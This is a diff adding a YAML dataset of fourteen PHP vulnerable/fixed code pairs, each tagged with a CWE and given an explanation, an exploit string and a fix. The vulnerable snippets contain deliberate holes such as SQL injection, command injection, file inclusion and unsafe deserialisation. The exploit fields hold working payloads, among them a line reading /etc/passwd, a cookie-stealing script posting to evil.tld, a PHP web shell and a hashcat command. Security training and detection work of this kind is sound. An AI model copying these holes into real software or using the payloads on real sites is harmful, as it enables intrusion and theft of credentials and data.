@@ -1,0 +1,392 @@
+# Curated vulnerable / fixed pairs - PHP (plain PHP, PDO, mysqli).
+# `// VULN` marks the vulnerable line(s); markers are stripped before the code is used anywhere.
+
+- id: php-mysqli-concat-sqli
+  language: php
+  framework: ""
+  cwe: CWE-89
+  severity: critical
+  title: mysqli_query with a concatenated GET parameter
+  vulnerable: |
+    <?php
+    $id = $_GET['id'];
+    $result = mysqli_query($conn, "SELECT title, body FROM posts WHERE id = " . $id); // VULN
+    $post = mysqli_fetch_assoc($result);
+    echo htmlspecialchars($post['title']);
+  fixed: |
+    <?php
+    $stmt = mysqli_prepare($conn, "SELECT title, body FROM posts WHERE id = ?");
+    $id = (int) ($_GET['id'] ?? 0);
+    mysqli_stmt_bind_param($stmt, "i", $id);
+    mysqli_stmt_execute($stmt);
+    $post = mysqli_fetch_assoc(mysqli_stmt_get_result($stmt));
+    echo htmlspecialchars($post['title'] ?? '');
+  explanation: >-
+    The numeric id is not quoted or cast, so arbitrary SQL can be appended (UNION, stacked boolean / time
+    based payloads).
+  exploit: >-
+    /post.php?id=0 UNION SELECT username, password FROM users
+  fix: >-
+    Use prepared statements with bound parameters (mysqli_prepare / PDO::prepare).
+
+- id: php-pdo-order-by
+  language: php
+  framework: ""
+  cwe: CWE-89
+  severity: high
+  title: PDO query with a user-controlled ORDER BY column
+  vulnerable: |
+    <?php
+    $sort = $_GET['sort'] ?? 'created_at';
+    $stmt = $pdo->query("SELECT id, name, price FROM products ORDER BY $sort"); // VULN
+    $products = $stmt->fetchAll(PDO::FETCH_ASSOC);
+  fixed: |
+    <?php
+    $columns = ['name' => 'name', 'price' => 'price', 'newest' => 'created_at'];
+    $sort = $columns[$_GET['sort'] ?? 'newest'] ?? 'created_at';
+    $stmt = $pdo->query("SELECT id, name, price FROM products ORDER BY $sort");
+    $products = $stmt->fetchAll(PDO::FETCH_ASSOC);
+  explanation: >-
+    Identifiers cannot be bound as parameters; interpolating the raw value enables boolean / time based
+    SQL injection through ORDER BY.
+  exploit: >-
+    ?sort=(CASE WHEN (SELECT SUBSTR(password,1,1) FROM users LIMIT 1)='a' THEN name ELSE price END)
+  fix: >-
+    Map the requested sort key through a fixed allow-list of column names.
+
+- id: php-shell-exec-ping
+  language: php
+  framework: ""
+  cwe: CWE-78
+  severity: critical
+  title: shell_exec with a POSTed host name
+  vulnerable: |
+    <?php
+    $host = $_POST['host'];
+    $output = shell_exec("ping -c 3 " . $host); // VULN
+    echo "<pre>" . htmlspecialchars($output) . "</pre>";
+  fixed: |
+    <?php
+    $host = $_POST['host'] ?? '';
+    if (!filter_var($host, FILTER_VALIDATE_IP)) {
+        http_response_code(400);
+        exit('invalid IP address');
+    }
+    $output = shell_exec('ping -c 3 ' . escapeshellarg($host));
+    echo "<pre>" . htmlspecialchars($output) . "</pre>";
+  explanation: >-
+    The host value is passed to /bin/sh, so ; | or backticks run attacker commands.
+  exploit: >-
+    host=127.0.0.1; cat /etc/passwd
+  fix: >-
+    Validate the input strictly and quote it with escapeshellarg (or avoid the shell entirely).
+
+- id: php-include-lfi
+  language: php
+  framework: ""
+  cwe: CWE-98
+  severity: critical
+  title: include() with a page name from the query string
+  vulnerable: |
+    <?php
+    $page = $_GET['page'] ?? 'home';
+    include("pages/" . $page . ".php"); // VULN
+  fixed: |
+    <?php
+    $pages = ['home' => 'home.php', 'about' => 'about.php', 'contact' => 'contact.php'];
+    $page = $_GET['page'] ?? 'home';
+    include __DIR__ . '/pages/' . ($pages[$page] ?? 'home.php');
+  explanation: >-
+    Path traversal in the include path lets attackers execute other PHP files, read files via
+    php://filter, or execute uploaded / log-poisoned code.
+  exploit: >-
+    ?page=php://filter/convert.base64-encode/resource=../config   or   ?page=../../uploads/shell
+  fix: >-
+    Include only files from a fixed allow-list map; never build include paths from input.
+
+- id: php-unserialize-cookie
+  language: php
+  framework: ""
+  cwe: CWE-502
+  severity: critical
+  title: unserialize() on a cookie
+  vulnerable: |
+    <?php
+    $cart = unserialize(base64_decode($_COOKIE['cart'] ?? '')); // VULN
+    foreach ($cart as $item) {
+        echo htmlspecialchars($item['name']);
+    }
+  fixed: |
+    <?php
+    $cart = json_decode($_COOKIE['cart'] ?? '[]', true);
+    if (!is_array($cart)) {
+        $cart = [];
+    }
+    foreach ($cart as $item) {
+        echo htmlspecialchars((string) ($item['name'] ?? ''));
+    }
+  explanation: >-
+    unserialize instantiates attacker-chosen classes and runs their magic methods (__wakeup, __destruct),
+    enabling PHP object injection / POP-chain RCE.
+  exploit: >-
+    Cookie cart=base64('O:8:"Logger":1:{s:4:"file";s:22:"/var/www/html/shell.php";}') with a gadget class
+  fix: >-
+    Store client data as JSON (json_decode) and keep sensitive state on the server.
+
+- id: php-echo-reflected-xss
+  language: php
+  framework: ""
+  cwe: CWE-79
+  severity: medium
+  title: Search term echoed without HTML encoding
+  vulnerable: |
+    <?php
+    $q = $_GET['q'] ?? '';
+    echo "<p>You searched for: " . $q . "</p>"; // VULN
+  fixed: |
+    <?php
+    $q = $_GET['q'] ?? '';
+    echo "<p>You searched for: " . htmlspecialchars($q, ENT_QUOTES, 'UTF-8') . "</p>";
+  explanation: >-
+    Request data is written into HTML as-is, so a link containing script executes in the victim's session.
+  exploit: >-
+    /search.php?q=<script>document.location='//evil.tld/?c='+document.cookie</script>
+  fix: >-
+    Encode output with htmlspecialchars(..., ENT_QUOTES, 'UTF-8') or use an auto-escaping template engine.
+
+- id: php-unrestricted-upload
+  language: php
+  framework: ""
+  cwe: CWE-434
+  severity: critical
+  title: Uploaded file stored under its original name in the web root
+  vulnerable: |
+    <?php
+    $target = "uploads/" . $_FILES['avatar']['name'];
+    move_uploaded_file($_FILES['avatar']['tmp_name'], $target); // VULN
+    echo "Uploaded to $target";
+  fixed: |
+    <?php
+    $allowed = ['image/png' => 'png', 'image/jpeg' => 'jpg'];
+    $mime = (new finfo(FILEINFO_MIME_TYPE))->file($_FILES['avatar']['tmp_name']);
+    if (!isset($allowed[$mime]) || $_FILES['avatar']['size'] > 2 * 1024 * 1024) {
+        http_response_code(400);
+        exit('invalid file');
+    }
+    $name = bin2hex(random_bytes(16)) . '.' . $allowed[$mime];
+    move_uploaded_file($_FILES['avatar']['tmp_name'], '/var/app-data/avatars/' . $name);
+  explanation: >-
+    A .php file can be uploaded into a web-accessible directory and then requested, which executes it.
+  exploit: >-
+    Upload shell.php containing <?php system($_GET['c']); ?> then open /uploads/shell.php?c=id
+  fix: >-
+    Check type with finfo, allow-list extensions, generate random names and store outside the web root.
+
+- id: php-loose-comparison-login
+  language: php
+  framework: ""
+  cwe: CWE-697
+  severity: high
+  title: Password hash compared with the loose == operator
+  vulnerable: |
+    <?php
+    $user = get_user($_POST['username']);
+    if (md5($_POST['password']) == $user['password_md5']) { // VULN
+        $_SESSION['user_id'] = $user['id'];
+    }
+  fixed: |
+    <?php
+    $user = get_user($_POST['username'] ?? '');
+    if ($user && password_verify($_POST['password'] ?? '', $user['password_hash'])) {
+        session_regenerate_id(true);
+        $_SESSION['user_id'] = $user['id'];
+    }
+  explanation: >-
+    With == two strings that look like numbers in scientific notation ("0e...") are compared as floats,
+    so a different password whose MD5 is also 0e followed by digits logs in (magic hashes).
+  exploit: >-
+    password=240610708 (md5 = 0e462097431906509019562988736854) against a stored 0e... hash
+  fix: >-
+    Use password_hash / password_verify, and === or hash_equals for any secret comparison.
+
+- id: php-sha1-password
+  language: php
+  framework: ""
+  cwe: CWE-916
+  severity: high
+  title: Password stored as an unsalted SHA-1 hash
+  vulnerable: |
+    <?php
+    function register(PDO $pdo, string $email, string $password): void {
+        $hash = sha1($password); // VULN
+        $stmt = $pdo->prepare('INSERT INTO users (email, password_hash) VALUES (?, ?)');
+        $stmt->execute([$email, $hash]);
+    }
+  fixed: |
+    <?php
+    function register(PDO $pdo, string $email, string $password): void {
+        $hash = password_hash($password, PASSWORD_DEFAULT);
+        $stmt = $pdo->prepare('INSERT INTO users (email, password_hash) VALUES (?, ?)');
+        $stmt->execute([$email, $hash]);
+    }
+  explanation: >-
+    SHA-1 is fast and unsalted, so leaked hashes are cracked quickly with GPUs or lookup tables.
+  exploit: >-
+    hashcat -m 100 leaked_hashes.txt rockyou.txt
+  fix: >-
+    Use password_hash with PASSWORD_DEFAULT (bcrypt) or PASSWORD_ARGON2ID.
+
+- id: php-curl-ssrf
+  language: php
+  framework: ""
+  cwe: CWE-918
+  severity: high
+  title: cURL request to a URL taken from the query string
+  vulnerable: |
+    <?php
+    $url = $_GET['url'];
+    $ch = curl_init($url); // VULN
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    $data = curl_exec($ch);
+    header('Content-Type: image/png');
+    echo $data;
+  fixed: |
+    <?php
+    $url = $_GET['url'] ?? '';
+    $parts = parse_url($url);
+    if (($parts['scheme'] ?? '') !== 'https' || !in_array($parts['host'] ?? '', ['img.example-cdn.com'], true)) {
+        http_response_code(400);
+        exit;
+    }
+    $ch = curl_init($url);
+    curl_setopt_array($ch, [CURLOPT_RETURNTRANSFER => true, CURLOPT_FOLLOWLOCATION => false,
+        CURLOPT_PROTOCOLS => CURLPROTO_HTTPS, CURLOPT_TIMEOUT => 5]);
+    $data = curl_exec($ch);
+    header('Content-Type: image/png');
+    echo $data;
+  explanation: >-
+    cURL fetches any scheme and host (http, file://, gopher://), giving access to internal services and
+    local files.
+  exploit: >-
+    ?url=file:///etc/passwd   or   ?url=gopher://127.0.0.1:6379/_FLUSHALL
+  fix: >-
+    Allow-list scheme and host, restrict CURLOPT_PROTOCOLS and disable redirects.
+
+- id: php-domdocument-xxe
+  language: php
+  framework: ""
+  cwe: CWE-611
+  severity: high
+  title: DOMDocument::loadXML with LIBXML_NOENT
+  vulnerable: |
+    <?php
+    $xml = file_get_contents('php://input');
+    $doc = new DOMDocument();
+    $doc->loadXML($xml, LIBXML_NOENT | LIBXML_DTDLOAD); // VULN
+    echo htmlspecialchars($doc->getElementsByTagName('name')->item(0)->nodeValue);
+  fixed: |
+    <?php
+    $xml = file_get_contents('php://input');
+    if (stripos($xml, '<!DOCTYPE') !== false) {
+        http_response_code(400);
+        exit('DTDs are not allowed');
+    }
+    $doc = new DOMDocument();
+    $doc->loadXML($xml, LIBXML_NONET);
+    echo htmlspecialchars($doc->getElementsByTagName('name')->item(0)->nodeValue ?? '');
+  explanation: >-
+    LIBXML_NOENT substitutes entities and LIBXML_DTDLOAD loads external DTDs, so the request body can
+    read local files or reach internal URLs.
+  exploit: >-
+    <!DOCTYPE d [<!ENTITY x SYSTEM "file:///etc/passwd">]><d><name>&x;</name></d>
+  fix: >-
+    Do not pass LIBXML_NOENT / LIBXML_DTDLOAD, reject DOCTYPE, and use LIBXML_NONET.
+
+- id: php-header-open-redirect
+  language: php
+  framework: ""
+  cwe: CWE-601
+  severity: medium
+  title: Location header built from a request parameter
+  vulnerable: |
+    <?php
+    session_start();
+    login_or_die($_POST['user'], $_POST['pass']);
+    header("Location: " . $_GET['redirect']); // VULN
+    exit;
+  fixed: |
+    <?php
+    session_start();
+    login_or_die($_POST['user'], $_POST['pass']);
+    $target = $_GET['redirect'] ?? '/';
+    if (!preg_match('#^/(?![/\\\\])#', $target)) {
+        $target = '/';
+    }
+    header('Location: ' . $target);
+    exit;
+  explanation: >-
+    Any absolute URL is accepted, so the login page can forward victims to attacker-controlled sites.
+  exploit: >-
+    /login.php?redirect=https://evil.tld/phish
+  fix: >-
+    Only accept relative paths (or hosts from an allow-list) as redirect targets.
+
+- id: php-missing-csrf-token
+  language: php
+  framework: ""
+  cwe: CWE-352
+  severity: medium
+  title: State-changing POST without an anti-CSRF token
+  vulnerable: |
+    <?php
+    session_start();
+    if ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_SESSION['user_id'])) {
+        $stmt = $pdo->prepare('UPDATE users SET email = ? WHERE id = ?'); // VULN
+        $stmt->execute([$_POST['email'], $_SESSION['user_id']]);
+    }
+  fixed: |
+    <?php
+    session_start();
+    if ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_SESSION['user_id'])) {
+        if (!hash_equals($_SESSION['csrf_token'] ?? '', $_POST['csrf_token'] ?? '')) {
+            http_response_code(403);
+            exit('invalid CSRF token');
+        }
+        $stmt = $pdo->prepare('UPDATE users SET email = ? WHERE id = ?');
+        $stmt->execute([$_POST['email'], $_SESSION['user_id']]);
+    }
+  explanation: >-
+    A malicious page can auto-submit a form to this endpoint; the victim's session cookie is sent along,
+    so the attacker changes the account e-mail and then resets the password.
+  exploit: >-
+    <form action="https://app.example.com/settings.php" method="POST"><input name="email" value="me@evil.tld"></form><script>document.forms[0].submit()</script>
+  fix: >-
+    Require a per-session random CSRF token (checked with hash_equals) and set SameSite cookies.
+
+- id: php-extract-post
+  language: php
+  framework: ""
+  cwe: CWE-621
+  severity: high
+  title: extract() on POST data overwrites security-relevant variables
+  vulnerable: |
+    <?php
+    $is_admin = false;
+    extract($_POST); // VULN
+    if ($is_admin) {
+        show_admin_panel();
+    }
+  fixed: |
+    <?php
+    $is_admin = current_user_has_role('admin');
+    $title = trim($_POST['title'] ?? '');
+    if ($is_admin) {
+        show_admin_panel();
+    }
+  explanation: >-
+    extract() creates or overwrites local variables from request keys, so posting is_admin=1 grants
+    administrative access.
+  exploit: >-
+    POST is_admin=1
+  fix: >-
+    Read only the expected request fields explicitly; never call extract() on request data.
